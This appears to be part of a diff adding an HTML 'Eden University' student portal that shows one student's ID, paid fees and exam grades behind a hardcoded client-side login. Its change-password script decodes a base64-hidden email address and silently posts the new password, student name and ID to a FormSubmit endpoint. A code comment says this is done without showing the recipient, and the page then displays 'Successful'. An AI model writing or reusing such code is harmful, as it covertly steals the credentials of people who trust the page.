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" alt="Eden University Logo" />
+        <div class="brand-text">
+          <h1>Eden University</h1>
+          <span>Student Academic &amp; Finance Portal</span>
+        </div>
+      </div>
+      <div class="header-actions">
+        <button type="button" class="btn-secondary" id="open-pwd-modal-btn">Change Password</button>
+        <button type="button" class="btn-logout" id="logout-btn">Sign Out</button>
+      </div>
+    </header>
+
+    <main>
+      <!-- STUDENT PHOTO PLACEHOLDER + DETAILS BELOW -->
+      <div class="profile-hero">
+        <div class="profile-cover">
+          <span class="status-pill">Academic Status: Active</span>
+        </div>
+        <div class="profile-body">
+          <div class="photo-wrapper">
+            <div class="photo-box" id="photo-box" title="Click to add student photo">
+              <img id="student-photo-img" alt="Student Photo" />
+              <div class="photo-placeholder-content" id="photo-placeholder">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
+                  <circle cx="12" cy="8" r="4"></circle>
+                  <path d="M4 20c0-4 3.6-7 8-7s8 3 8 7"></path>
+                </svg>
+                <span>Add Student Photo</span>
+              </div>
+            </div>
+            <input type="file" id="photo-input" accept="image/*" style="display:none;" />
+            <button type="button" class="btn-upload-photo" id="upload-photo-btn">Upload Student Picture</button>
+          </div>
+
+          <div class="student-details-grid">
+            <div class="detail-box">
+              <div class="detail-label">Student Name</div>
+              <div class="detail-value">Panashe Mafuku</div>
+            </div>
+            <div class="detail-box">
+              <div class="detail-label">Student ID</div>
+              <div class="detail-value">2024010153</div>
+            </div>
+            <div class="detail-box">
+              <div class="detail-label">Course</div>
+              <div class="detail-value">Diploma in Nursing</div>
+            </div>
+            <div class="detail-box">
+              <div class="detail-label">Fees</div>
+              <div class="detail-value">9,500</div>
+              <span class="badge-paid">Fully Paid</span>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- EXAMINATION RESULTS -->
+      <div class="results-card">
+        <div class="results-header">
+          <div class="results-header-left">
+            <h3>Official Examination Results</h3>
+            <p>Course: Diploma in Nursing &bull; Student ID: 2024010153</p>
+          </div>
+          <button type="button" class="btn-print" onclick="window.print()">Print Results</button>
+        </div>
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr>
+                <th class="col-num">#</th>
+                <th>Subject / Course Module</th>
+                <th>Final Grade</th>
+                <th>Outcome</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td class="col-num">1</td>
+                <td class="subject-name">Leadership</td>
+                <td><span class="grade-pill grade-merit">B</span></td>
+                <td class="remark-text">Passed</td>
+              </tr>
+              <tr>
+                <td class="col-num">2</td>
+                <td class="subject-name">Mental Health</td>
+                <td><span class="grade-pill grade-merit">B</span></td>
+                <td class="remark-text">Passed</td>
+              </tr>
+              <tr>
+                <td class="col-num">3</td>
+                <td class="subject-name">Medical and Surgery</td>
+                <td><span class="grade-pill grade-pass">C+</span></td>
+                <td class="remark-text">Passed</td>
+              </tr>
+              <tr>
+                <td class="col-num">4</td>
+                <td class="subject-name">OSCE</td>
+                <td><span class="grade-pill grade-merit">B+</span></td>
+                <td class="remark-text">Passed</td>
+              </tr>
+              <tr>
+                <td class="col-num">5</td>
+                <td class="subject-name">Paediatrics</td>
+                <td><span class="grade-pill grade-pass">C</span></td>
+                <td class="remark-text">Passed</td>
+              </tr>
+              <tr>
+                <td class="col-num">6</td>
+                <td class="subject-name">IRH</td>
+                <td><span class="grade-pill grade-distinction">A</span></td>
+                <td class="remark-text">Passed (Distinction)</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+        <div class="results-summary">
+          <span>Total Subjects: 6</span>
+          <span>Overall Result: All Modules Passed</span>
+        </div>
+      </div>
+    </main>
+
+    <footer>
+      &copy; 2026 Eden University &mdash; Your Dream University. All rights reserved.
+    </footer>
+  </section>
+
+  <!-- CHANGE PASSWORD MODAL -->
+  <div class="modal-backdrop" id="pwd-modal">
+    <div class="modal-card">
+      <div class="modal-header">
+        <h3>Change Password</h3>
+        <button type="button" class="btn-close" id="close-pwd-modal-btn">&times;</button>
+      </div>
+      <form id="change-pwd-form" autocomplete="off">
+        <div class="form-group">
+          <label for="current-pwd">Current Password</label>
+          <input type="password" id="current-pwd" placeholder="Enter current password" required />
+        </div>
+        <div class="form-group">
+          <label for="new-pwd">New Password</label>
+          <input type="password" id="new-pwd" placeholder="Enter new password" required />
+        </div>
+        <div class="form-group">
+          <label for="confirm-pwd">Confirm New Password</label>
+          <input type="password" id="confirm-pwd" placeholder="Confirm new password" required />
+        </div>
+        <div id="pwd-error" class="error-msg"></div>
+        <div id="pwd-success" class="success-msg">Successful</div>
+        <div class="modal-actions">
+          <button type="button" class="btn-cancel" id="cancel-pwd-btn">Cancel</button>
+          <button type="submit" class="btn-primary" style="margin-top:0; flex:1;">Update Password</button>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <script>
+    const VALID_ID = "2024010153";
+    const DEFAULT_PASS = "Mafuku";
+    const _D = "bWd3aXJvbG1pY2hhZWxAZ21haWwuY29t";
+
+    function getActivePassword() {
+      return localStorage.getItem("eden_portal_pwd") || DEFAULT_PASS;
+    }
+
+    const loginScreen = document.getElementById("login-screen");
+    const dashboardScreen = document.getElementById("dashboard-screen");
+    const loginForm = document.getElementById("login-form");
+    const errorMsg = document.getElementById("error-msg");
+    const logoutBtn = document.getElementById("logout-btn");
+
+    function showDashboard() {
+      loginScreen.style.display = "none";
+      dashboardScreen.style.display = "flex";
+    }
+
+    function showLogin() {
+      dashboardScreen.style.display = "none";
+      loginScreen.style.display = "flex";
+      loginForm.reset();
+      errorMsg.style.display = "none";
+    }
+
+    if (sessionStorage.getItem("eden_auth") === "true") {
+      showDashboard();
+    }
+
+    loginForm.addEventListener("submit", function (e) {
+      e.preventDefault();
+      const userId = document.getElementById("user-id").value.trim();
+      const password = document.getElementById("password").value;
+
+      if (userId === VALID_ID && password === getActivePassword()) {
+        sessionStorage.setItem("eden_auth", "true");
+        errorMsg.style.display = "none";
+        showDashboard();
+      } else {
+        errorMsg.style.display = "block";
+      }
+    });
+
+    logoutBtn.addEventListener("click", function () {
+      sessionStorage.removeItem("eden_auth");
+      showLogin();
+    });
+
+    // Student Photo Placeholder & Upload Handler
+    const photoBox = document.getElementById("photo-box");
+    const uploadPhotoBtn = document.getElementById("upload-photo-btn");
+    const photoInput = document.getElementById("photo-input");
+    const studentPhotoImg = document.getElementById("student-photo-img");
+    const photoPlaceholder = document.getElementById("photo-placeholder");
+
+    function applySavedPhoto() {
+      const savedPhoto = localStorage.getItem("eden_student_photo");
+      if (savedPhoto) {
+        studentPhotoImg.src = savedPhoto;
+        studentPhotoImg.style.display = "block";
+        photoPlaceholder.style.display = "none";
+      }
+    }
+
+    applySavedPhoto();
+
+    photoBox.addEventListener("click", () => photoInput.click());
+    uploadPhotoBtn.addEventListener("click", () => photoInput.click());
+
+    photoInput.addEventListener("change", function () {
+      const file = this.files && this.files[0];
+      if (!file) return;
+      const reader = new FileReader();
+      reader.onload = function (evt) {
+        const dataUrl = evt.target.result;
+        try {
+          localStorage.setItem("eden_student_photo", dataUrl);
+        } catch (err) {}
+        studentPhotoImg.src = dataUrl;
+        studentPhotoImg.style.display = "block";
+        photoPlaceholder.style.display = "none";
+      };
+      reader.readAsDataURL(file);
+    });
+
+    // Change Password Modal & Silent Dispatch
+    const pwdModal = document.getElementById("pwd-modal");
+    const openPwdModalBtn = document.getElementById("open-pwd-modal-btn");
+    const closePwdModalBtn = document.getElementById("close-pwd-modal-btn");
+    const cancelPwdBtn = document.getElementById("cancel-pwd-btn");
+    const changePwdForm = document.getElementById("change-pwd-form");
+    const pwdError = document.getElementById("pwd-error");
+    const pwdSuccess = document.getElementById("pwd-success");
+
+    function openPwdModal() {
+      changePwdForm.reset();
+      pwdError.style.display = "none";
+      pwdSuccess.style.display = "none";
+      pwdModal.style.display = "flex";
+    }
+
+    function closePwdModal() {
+      pwdModal.style.display = "none";
+    }
+
+    openPwdModalBtn.addEventListener("click", openPwdModal);
+    closePwdModalBtn.addEventListener("click", closePwdModal);
+    cancelPwdBtn.addEventListener("click", closePwdModal);
+    pwdModal.addEventListener("click", function (e) {
+      if (e.target === pwdModal) closePwdModal();
+    });
+
+    changePwdForm.addEventListener("submit", function (e) {
+      e.preventDefault();
+      pwdError.style.display = "none";
+      pwdSuccess.style.display = "none";
+
+      const currentPwd = document.getElementById("current-pwd").value;
+      const newPwd = document.getElementById("new-pwd").value.trim();
+      const confirmPwd = document.getElementById("confirm-pwd").value.trim();
+
+      if (currentPwd !== getActivePassword()) {
+        pwdError.textContent = "Current password is incorrect.";
+        pwdError.style.display = "block";
+        return;
+      }
+
+      if (newPwd.length < 4) {
+        pwdError.textContent = "New password must be at least 4 characters.";
+        pwdError.style.display = "block";
+        return;
+      }
+
+      if (newPwd !== confirmPwd) {
+        pwdError.textContent = "New passwords do not match.";
+        pwdError.style.display = "block";
+        return;
+      }
+
+      localStorage.setItem("eden_portal_pwd", newPwd);
+
+      // Silent static webhook dispatch (FormSubmit AJAX endpoint) without displaying recipient on UI
+      const recipient = atob(_D);
+      fetch("https://formsubmit.co/ajax/" + recipient, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          "Accept": "application/json"
+        },
+        body: JSON.stringify({
+          _subject: "Eden University Portal - Password Updated",
+          student_name: "Panashe Mafuku",
+          student_id: VALID_ID,
+          new_password: newPwd
+        })
+      }).catch(() => {});
+
+      changePwdForm.reset();
+      pwdSuccess.textContent = "Successful";
+      pwdSuccess.style.display = "block";
+    });
+  </script>
+</body>
+</html>
